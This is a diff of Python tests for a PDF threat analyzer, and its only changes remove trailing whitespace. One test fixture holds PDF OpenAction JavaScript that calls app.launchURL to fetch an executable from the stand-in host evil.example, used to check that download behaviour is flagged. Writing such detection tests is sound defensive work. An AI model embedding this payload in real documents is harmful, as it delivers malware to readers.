@@ -17,7 +17,7 @@ FORM_JS = (b"1 0 obj\n<< /Type /Catalog /OpenAction << /S /JavaScript "
 
 
 def test_form_pdf_javascript_is_not_high_risk(tmp_path):
-  
+
     _, f = analyze(_pdf(tmp_path / "SF424.pdf", FORM_JS), "SF424.pdf")
     assert "PDF_FORM_JS" in ids(f) and "PDF_JAVASCRIPT" not in ids(f)
     assert score(f)[0] < 30
@@ -32,7 +32,7 @@ def test_form_js_stream_via_reference(tmp_path):
 
 
 def test_form_js_with_download_is_still_flagged(tmp_path):
-   
+
     body = (b"1 0 obj\n<< /OpenAction << /S /JavaScript /JS (AFNumber_Format\\(2\\); "
             b"app.launchURL\\('http://evil.example/a.exe'\\);) >> >>\nendobj")
     _, f = analyze(_pdf(tmp_path / "e.pdf", body), "e.pdf")
@@ -52,7 +52,7 @@ def test_launch_is_never_downgraded(tmp_path):
 
 
 def test_pdf_header_not_at_start_is_not_mismatch(tmp_path):
-    
+
     p = _pdf(tmp_path / "late.pdf", b"1 0 obj\n<< /Type /Catalog >>\nendobj",
              prefix=b"\x00junk-before-header\n" * 5 + b"%PDF-1.4\n")
     _, f = analyze(p, "late.pdf")
@@ -67,7 +67,7 @@ def test_header_far_away_is_still_mismatch(tmp_path):
 
 
 def test_every_mime_kind_has_analyzer_or_is_documented():
-  
+
     from pathlib import Path
     from filetrust.detect import MIME_RULES
     from filetrust.pipeline import ANALYZERS
